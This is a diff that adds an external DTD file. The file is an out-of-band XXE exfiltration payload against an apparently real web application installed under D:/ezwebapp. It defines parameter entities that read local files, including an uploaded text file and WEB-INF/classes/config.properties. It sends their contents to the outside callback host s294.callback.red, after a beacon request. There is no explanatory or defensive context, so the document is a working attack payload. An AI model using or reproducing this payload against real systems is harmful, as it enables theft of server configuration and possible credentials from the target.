@@ -1,0 +1,14 @@
+<!ENTITY % b SYSTEM "http://s294.callback.red/i028-t1-ct-beacon-8f4a2c">
+%b;
+<!ENTITY % empty "">
+<!ENTITY % e_empty "<!ENTITY &#x25; x_empty SYSTEM 'http://s294.callback.red/i028-t1-ct-empty-8f4a2c?d=%empty;'>">
+%e_empty;
+%x_empty;
+<!ENTITY % pos SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/upload/webplatform/interaction/1797591829588.txt">
+<!ENTITY % e_pos "<!ENTITY &#x25; x_pos SYSTEM 'http://s294.callback.red/i028-t1-ct-pos-8f4a2c?d=%pos;'>">
+%e_pos;
+%x_pos;
+<!ENTITY % cfg SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/config.properties">
+<!ENTITY % e_cfg "<!ENTITY &#x25; x_cfg SYSTEM 'http://s294.callback.red/i028-t1-ct-config-8f4a2c?d=%cfg;'>">
+%e_cfg;
+%x_cfg;
